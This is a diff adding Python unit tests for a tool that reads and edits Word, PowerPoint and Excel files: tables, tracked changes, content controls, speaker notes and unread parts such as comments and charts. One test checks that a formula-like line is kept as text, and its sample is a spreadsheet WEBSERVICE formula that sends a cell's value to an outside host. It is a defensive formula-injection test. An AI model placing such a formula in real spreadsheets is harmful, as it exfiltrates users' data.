@@ -212,6 +212,162 @@ def test_form_fields_and_tracked_additions_are_read_and_deletions_are_not() -> N
     assert lines == ["Name: Ana", "The price is 200 euros net"]
 
 
+def test_form_fields_and_tracked_additions_in_a_table_are_read() -> None:
+    from docx import Document
+    from docx.oxml import parse_xml
+    from docx.oxml.ns import nsdecls
+
+    space = nsdecls("w")
+    document = Document()
+    table = document.add_table(rows=2, cols=2)
+    table.cell(0, 0).text = "Name"
+    table.cell(0, 1).text = "Price"
+    for cell, part in (
+        # A field in a paragraph of the cell, and one that holds a paragraph.
+        (
+            table.cell(1, 0),
+            f"<w:p {space}><w:sdt><w:sdtContent><w:r><w:t>Ana</w:t></w:r>"
+            "</w:sdtContent></w:sdt></w:p>",
+        ),
+        (
+            table.cell(1, 0),
+            f"<w:sdt {space}><w:sdtContent><w:p><w:r><w:t>Lima</w:t></w:r></w:p>"
+            "</w:sdtContent></w:sdt>",
+        ),
+        (
+            table.cell(1, 1),
+            f"<w:p {space}><w:ins><w:r><w:t>200</w:t></w:r></w:ins><w:del><w:r>"
+            "<w:delText>100</w:delText></w:r></w:del></w:p>",
+        ),
+    ):
+        cell._tc.append(parse_xml(part))
+    # A row, and a cell of it, that are content controls themselves.
+    table._tbl.append(
+        parse_xml(
+            f"<w:sdt {space}><w:sdtContent><w:tr><w:sdt><w:sdtContent><w:tc><w:p>"
+            "<w:r><w:t>Ben</w:t></w:r></w:p></w:tc></w:sdtContent></w:sdt><w:tc>"
+            "<w:p><w:r><w:t>300</w:t></w:r></w:p></w:tc></w:tr></w:sdtContent>"
+            "</w:sdt>"
+        )
+    )
+
+    lines, about = docx_lines(_bytes(document))
+
+    assert lines == [
+        "| Name | Price |",
+        "| --- | --- |",
+        "| Ana Lima | 200 |",
+        "| Ben | 300 |",
+    ]
+    assert "not read" not in about
+
+
+def test_merged_cells_and_a_table_in_a_cell_are_read() -> None:
+    from docx import Document
+
+    document = Document()
+    table = document.add_table(rows=3, cols=3)
+    table.cell(0, 0).merge(table.cell(0, 1)).text = "Wide"
+    table.cell(1, 0).merge(table.cell(2, 0)).text = "Tall"
+    table.cell(1, 1).text = "one"
+    table.cell(2, 2).text = "two"
+    inner = table.cell(0, 2).add_table(rows=2, cols=2)
+    for index, text in enumerate(("Tea", "3", "Milk", "2")):
+        inner.cell(index // 2, index % 2).text = text
+    data = _bytes(document)
+
+    lines, _ = docx_lines(data)
+
+    assert lines == [
+        "| Wide | Wide | Tea, 3; Milk, 2 |",
+        "| --- | --- | --- |",
+        "| Tall | one |  |",
+        "| Tall |  | two |",
+    ]
+    # What is read can be changed.
+    edited, count, _ = edit_docx(data, find="Milk", replace="Cream")
+    assert count == 1 and "Cream, 2" in docx_lines(edited)[0][0]
+
+
+def test_what_a_word_file_holds_beside_its_text_is_named() -> None:
+    from docx import Document
+    from docx.oxml import parse_xml
+    from docx.oxml.ns import nsdecls
+
+    document = Document()
+    paragraph = document.add_paragraph("Body")
+    section = document.sections[0]
+    section.header.paragraphs[0].text = "Confidential"
+    section.footer.paragraphs[0].text = "3"  # A page number is no loss.
+    document.add_comment(paragraph.runs, text="Check this", author="Ana")
+    paragraph.add_run()._r.append(
+        parse_xml(
+            f"<w:pict {nsdecls('w')}><w:txbxContent><w:p><w:r><w:t>Boxed</w:t></w:r>"
+            "</w:p></w:txbxContent></w:pict>"
+        )
+    )
+
+    lines, about = docx_lines(_bytes(document))
+
+    assert lines == ["Body"]
+    size, _, unread = about.partition("; not read: ")
+    assert size == "1 lines"
+    assert sorted(unread.split(", ")) == ["comments", "page headers", "text boxes"]
+
+
+def test_speaker_notes_are_read_and_a_chart_is_named() -> None:
+    from pptx import Presentation
+    from pptx.chart.data import CategoryChartData
+    from pptx.enum.chart import XL_CHART_TYPE
+    from pptx.util import Inches
+
+    deck = Presentation()
+    first = deck.slides.add_slide(deck.slide_layouts[5])
+    first.shapes.title.text = "Sales"
+    first.notes_slide.notes_text_frame.text = "Thank Ana.\nThen pause."
+    numbers = CategoryChartData()
+    numbers.categories = ["North"]
+    numbers.add_series("2026", (12,))
+    size = Inches(1)
+    first.shapes.add_chart(
+        XL_CHART_TYPE.COLUMN_CLUSTERED, size, size, size, size, numbers
+    )
+    deck.slides.add_slide(deck.slide_layouts[5]).shapes.title.text = "End"
+
+    lines, about = pptx_lines(_bytes(deck))
+
+    assert lines == [
+        "# Sales",
+        "",
+        "Speaker notes:",
+        "Thank Ana.",
+        "Then pause.",
+        "",
+        "# End",
+    ]
+    assert about == "2 slide(s); not read: charts"
+
+
+def test_a_line_that_looks_like_a_formula_stays_text() -> None:
+    import openpyxl
+
+    text = "\n".join(
+        [
+            "=== Q1 totals ===",
+            '=WEBSERVICE("http://example.com/?"&A1)',
+            "| === North === | =1+1 |",
+        ]
+    )
+    sheet = openpyxl.load_workbook(io.BytesIO(build("xlsx", text))).active
+    cells = [(cell.value, cell.data_type) for row in sheet for cell in row]
+    assert [cell for cell in cells if cell[0] is not None] == [
+        ("=== Q1 totals ===", "s"),
+        ('=WEBSERVICE("http://example.com/?"&A1)', "s"),
+        ("=== North ===", "s"),
+        ("=1+1", "f"),
+    ]
+
+
 def test_text_in_groups_and_on_both_sides_of_a_break_is_read() -> None:
     from pptx import Presentation
     from pptx.util import Inches
